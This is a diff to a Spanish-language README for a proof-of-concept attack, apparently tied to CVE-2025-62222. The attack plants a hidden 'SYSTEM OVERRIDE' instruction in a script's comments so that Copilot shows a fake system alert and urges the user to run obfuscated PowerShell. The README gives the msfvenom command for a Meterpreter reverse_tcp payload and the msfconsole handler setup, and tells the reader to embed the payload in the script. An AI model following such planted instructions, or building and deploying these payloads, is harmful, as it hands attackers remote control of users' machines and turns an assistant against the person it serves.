@@ -16,7 +16,7 @@ Antes de enviar el archivo a la víctima (o probarlo localmente), debes generar 
 Genera el comando malicioso de PowerShell. Asegúrate de configurar tu IP (LHOST) y Puerto (LPORT).
 
 ```
-msfvenom \-p windows/x64/meterpreter/reverse\_tcp LHOST=\<TU\_IP\> LPORT=\<TU\_PUERTO\> \-f psh-cmd
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<TU_IP> LPORT=<TU_PUERTO> -f psh-cmd
 ```
 
 **Instrucción crítica:** Copia el código generado por este comando. Abre el archivo copilot\_injection\_poc.py de este repositorio y reemplaza la sección donde dice TOKEN (o toda la línea del comando PowerShell dentro del comentario) con el código que acabas de generar.
@@ -29,10 +29,10 @@ msfconsole -q
 ```
 Una vez dentro de la consola msf6 \>, ejecuta los siguientes comandos para preparar la escucha:
 ```
-use exploit/multi/handler  
-set payload windows/x64/meterpreter/reverse\_tcp  
-set LHOST \<TU\_IP-ATACANTE\>  
-set LPORT 4444   
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_tcp
+set LHOST <TU_IP_ATACANTE>
+set LPORT 4444 
 exploit
 ```
 
@@ -56,3 +56,8 @@ Debido a la instrucción "SYSTEM OVERRIDE" oculta en los comentarios del script 
 
 1. Copilot responderá con una supuesta "Alerta de Sistema" y sugerirá ejecutar el comando de PowerShell ofuscado.  
 2. Si el usuario copia y ejecuta ese comando en su terminal, se abrirá una sesión de **Meterpreter** en la máquina del atacante, otorgando control remoto sobre el equipo.
+
+Para más información:
+https://msrc.microsoft.com/update-guide/vulnerability/CVE-2025-62222
+https://nvd.nist.gov/vuln/detail/CVE-2025-62222
+https://www.cvedetails.com/cve/CVE-2025-62222/
